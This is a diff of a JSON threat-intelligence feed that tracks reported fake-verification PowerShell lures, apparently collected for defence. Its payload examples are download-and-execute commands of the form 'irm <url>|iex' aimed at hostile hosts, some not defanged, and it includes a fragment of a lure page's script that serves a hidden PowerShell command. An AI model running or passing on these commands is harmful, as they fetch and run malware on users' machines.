@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 56,
-    "ReportCount": 56,
+    "DistinctPayloadCount": 62,
+    "ReportCount": 62,
     "FirstSeen": "2026-11-22T10:02:50.046000+00:00",
-    "LastSeen": "2026-11-28T23:52:09.852000+00:00",
+    "LastSeen": "2026-11-29T00:37:48.492000+00:00",
     "ReportIds": [
       "cmwro4vsm2qpw0omlz9qmz51u",
       "cmwrpci4a2rj30omlkcmoos2p",
@@ -61,18 +61,30 @@
       "cmx10ua6h04h80omlb4mxomfq",
       "cmx11k8hk04yc0omlybs7rvx7",
       "cmx12cuky053b0omluxgkznzj",
-      "cmx12eiq5054v0omlxc7womop"
+      "cmx12eiq5054v0omlxc7womop",
+      "cmx137ojd05ir0omlmsboobya",
+      "cmx139x3y05jw0omlwctgqu42",
+      "cmx13cij905n20oml0wlnp48y",
+      "cmx13g3ix05p90oml4kkk7wmc",
+      "cmx13xljh05zi0oml3sho64yk",
+      "cmx1417wm060u0omlgtd7pxrz"
     ],
     "PayloadExamples": [
       "(irm 'https://cfverification[.]com/8pchkbdes5/0092e398076894fb')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/014bbbbd8e24b58e')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/0273032ccfc498f2')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/0c3859e5cf4da209')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/0e665d1845656fe6')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/3a4daf934c04cc2f')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/3b14c98570a36239')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/4632f466f573fdba')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/49a7c7ce818bb646')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/67416cd003c63d88')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/6ae84369bb5aa5a7')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/a0fdecfa42aa3775')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/a9e0b4d731d02e3f')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/abaa0e2b9cbc0f2d')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/acd66c0ba8813f0c')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/b2894c9543046b52')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/d1b4f0eade2f727b')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/e6dac4810b0a472b')|iex",
@@ -124,13 +136,11 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 56,
-    "ReportCount": 56,
-    "FirstSeen": "2026-11-22T00:10:10.523000+00:00",
-    "LastSeen": "2026-11-28T23:03:29.963000+00:00",
+    "DistinctPayloadCount": 55,
+    "ReportCount": 55,
+    "FirstSeen": "2026-11-22T00:56:18.622000+00:00",
+    "LastSeen": "2026-11-29T00:37:19.617000+00:00",
     "ReportIds": [
-      "cmwr2ypwb29gj0omlf48po5rs",
-      "cmwr3jq8o2aa40oml2lcavt5m",
       "cmwr4m1rl2b0o0omlqujsc9z5",
       "cmwra2jib2ga20oml2najpclq",
       "cmwrgnlfo2k4c0omlo06v7ukp",
@@ -184,7 +194,8 @@
       "cmx0yk8u703h30omlz53yvrhf",
       "cmx0yl00a03jo0oml18un1w74",
       "cmx10akyf043g0oml1ojseymr",
-      "cmx10nxpq04ap0omlbdjydasj"
+      "cmx10nxpq04ap0omlbdjydasj",
+      "cmx140llu060b0oml281xrmol"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -203,6 +214,7 @@
       "irm 'browse-login[.]info/eaa84dd940b7e8af'|iex;",
       "irm 'browse-login[.]info/edef55d135d02fe5'|iex;",
       "irm 'browse-login[.]info/eeab68657283de12'|iex;",
+      "irm 'codes-veri.beer/3f18fab7334aff64'|iex;",
       "irm 'codes-veri.beer/41c8409a65e6460e'|iex;",
       "irm 'codes-veri.beer/430b6c6862caa0db'|iex;",
       "irm 'codes-veri.beer/45dd8a348b91d99e'|iex;",
@@ -217,7 +229,6 @@
       "irm 'codes-veri.beer/d0d8e6a6a4100cd9'|iex;",
       "irm 'img-codes-cloude[.]info/0c422f1bf6150bfd'|iex;",
       "irm 'img-codes-cloude[.]info/10fb6db048d0ef86'|iex;",
-      "irm 'img-codes-cloude[.]info/2a045945bf71a565'|iex;",
       "irm 'img-codes-cloude[.]info/2d2266c36f199d9a'|iex;",
       "irm 'img-codes-cloude[.]info/3103db9e23ffe1f2'|iex;",
       "irm 'img-codes-cloude[.]info/3458de5112653301'|iex;",
@@ -232,7 +243,6 @@
       "irm 'img-codes-cloude[.]info/783f029f67e20c9d'|iex;",
       "irm 'img-codes-cloude[.]info/830dbb6c74bd64f3'|iex;",
       "irm 'img-codes-cloude[.]info/8b7f0c443dc9c01c'|iex;",
-      "irm 'img-codes-cloude[.]info/8db6c20bbab6276e'|iex;",
       "irm 'img-codes-cloude[.]info/8f7a30a49be53085'|iex;",
       "irm 'img-codes-cloude[.]info/90ee51f2617da38c'|iex;",
       "irm 'img-codes-cloude[.]info/a032e303c32e5dfc'|iex;",
@@ -279,9 +289,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
-    "ReportCount": 32,
+    "ReportCount": 33,
     "FirstSeen": "2026-11-22T04:08:39.055000+00:00",
-    "LastSeen": "2026-11-28T19:43:10.206000+00:00",
+    "LastSeen": "2026-11-29T00:32:52.041000+00:00",
     "ReportIds": [
       "cmwrbhefp2hzv0omlbe37fsqt",
       "cmwrd2dg22ir70omlf543udnz",
@@ -314,7 +324,8 @@
       "cmwydmynx0hj60omlvef1h679",
       "cmwydnli80hkh0oml9je3ct2q",
       "cmwz2jbcw0ief0omlg3kvw0zx",
-      "cmx0tib7n00rc0omlp5klvgr1"
+      "cmx0tib7n00rc0omlp5klvgr1",
+      "cmx13uv4u05x00oml78lwjpnx"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/bc99-45b9-a035-f6af7c134dd7/-/raw/main/7F5-4410-9a93-F371ffdFaF84 | IEX",
@@ -644,6 +655,19 @@
     ],
     "PayloadExamples": [
       "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit'; var serverPayloadPromise = sendRequestToServer({ action: 'dl', k: API_AUTH_KEY, os: TARGET_OPERATING_SYSTEM, vid: UNIQUE_VISITOR_ID, ref: location.href, ray: RAY_TRACKING_ID }) .then(function(response) { return response.text(); }) .then(function(hexResponse) { return decodeServerResponse(hexResponse); }) .then(function(decodedData) { REDIRECT_URL = decodedData.redir || ''; return MALICIOUS_POWERSHELL_COMMAND; }) .catch(function() { return MALICIOUS_POWERSHELL_COMMAND; }); function waitForExecutionToken(token) { if (!token) return; var startTimestamp = Date.now(); var isDone = false; var isInstructionHidden = false; function markAsExecuted() { if (!TEST_MODE) { try { localStorage.setItem(LOCAL_STORAGE_KEY, '1'); } catch (error) { } } } function hideInstructionModal() { if (isInstructionHidden) return; isInstructionHidden = true; if (modalElement) { modalElement.classList.remove('active'); } } function completeVerification() { if (isDone) return; isDone = true; if (modalElement) { modalElement.classList.remove('active'); } if (spinnerElement) { spinnerElement.style.display = 'none'; } var check"
+    ]
+  },
+  {
+    "Pattern": "sal a iex;irm <URL>|a",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-11-29T00:44:43.603000+00:00",
+    "LastSeen": "2026-11-29T00:44:43.603000+00:00",
+    "ReportIds": [
+      "cmx14a46c062y0omlgc8om30q"
+    ],
+    "PayloadExamples": [
+      "sal a iex;irm quickrun31.cc/fu1kzzs|a"
     ]
   }
 ]
